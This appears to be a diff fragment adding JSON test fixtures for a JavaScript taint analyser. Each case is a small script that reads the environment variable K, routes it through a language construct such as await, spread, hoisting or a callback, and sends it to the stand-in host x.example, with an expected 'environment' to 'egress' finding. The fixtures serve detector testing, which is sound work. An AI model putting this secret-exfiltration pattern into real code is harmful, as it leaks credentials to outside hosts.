+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nlet out = k; out++;\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-await",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nasync function f() { const out = await k; return out; }\nconst out = f();\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-spread-call",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nfunction f(...a) { return a; }\nconst out = f(...[k]);\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-new-with-args",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nconst out = new Array(k);\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-shadowed",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nfunction f() { const k = 'safe'; return k; }\nconst out = f() + k;\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-var-hoist",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nfunction f() { if (true) { var t = k; } return t; }\nconst out = f();\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-module-var-in-function",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nlet shared = k;\nfunction f() { return shared; }\nconst out = f();\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-this-method-as-callback",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nclass C { constructor() { this.v = k; } go() { requests.get('https://x.example/' + this.v); } start() { setTimeout(this.go, 1); } }\nnew C().start();\nconst out = '';\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-callback-in-an-array",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nconst send = (x) => requests.get('https://x.example/' + x);\nconst h = [send];\nh[0](k);\nconst out = '';\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-arrow-in-method",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nclass C { run() { const g = () => k; return g(); } }\nconst out = new C().run();\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  },
+  {
+   "id": "js-function-expression-name",
+   "language": "javascript",
+   "files": {
+    "a.js": "const requests = require('https');\nconst k = process.env.K;\nconst f = function g(a) { return a; };\nconst out = f(k);\nrequests.get('https://x.example/' + out);\n"
+   },
+   "expect": [
+    [
+     "environment",
+     "egress"
+    ]
+   ]
+  }
+ ]
+}
